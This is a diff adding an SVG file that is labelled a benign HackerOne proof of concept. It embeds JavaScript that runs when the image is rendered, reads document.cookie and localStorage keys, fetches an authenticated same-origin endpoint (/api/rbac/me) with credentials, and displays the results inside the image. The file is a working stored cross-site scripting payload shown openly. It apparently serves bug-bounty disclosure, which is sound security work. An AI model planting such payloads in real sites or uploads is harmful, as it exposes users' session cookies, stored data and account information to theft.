@@ -1,0 +1,18 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="700" height="220">
+  <text x="10" y="24" font-size="15" fill="#45007F">notnikhil HackerOne PoC - benign</text>
+  <text id="o" x="10" y="54" font-size="14" fill="#c00"></text>
+  <text id="c" x="10" y="80" font-size="12" fill="#333"></text>
+  <text id="l" x="10" y="106" font-size="12" fill="#333"></text>
+  <text id="f" x="10" y="132" font-size="12" fill="#333"></text>
+  <script type="text/javascript"><![CDATA[
+    try {
+      document.title = 'notnikhil-xss:' + document.location.origin;
+      document.getElementById('o').textContent = 'JS EXECUTED on origin: ' + document.location.origin;
+      document.getElementById('c').textContent = 'cookies: ' + String(document.cookie).slice(0,120);
+      document.getElementById('l').textContent = 'localStorage keys: ' + Object.keys(localStorage).join(',').slice(0,160);
+      fetch('/api/rbac/me', {credentials:'include'}).then(function(r){return r.text()}).then(function(t){
+        document.getElementById('f').textContent = 'same-origin /api/rbac/me -> ' + t.slice(0,120);
+      }).catch(function(e){ document.getElementById('f').textContent = 'fetch err ' + e; });
+    } catch (e) { document.getElementById('o').textContent = 'err ' + e; }
+  ]]></script>
+</svg>
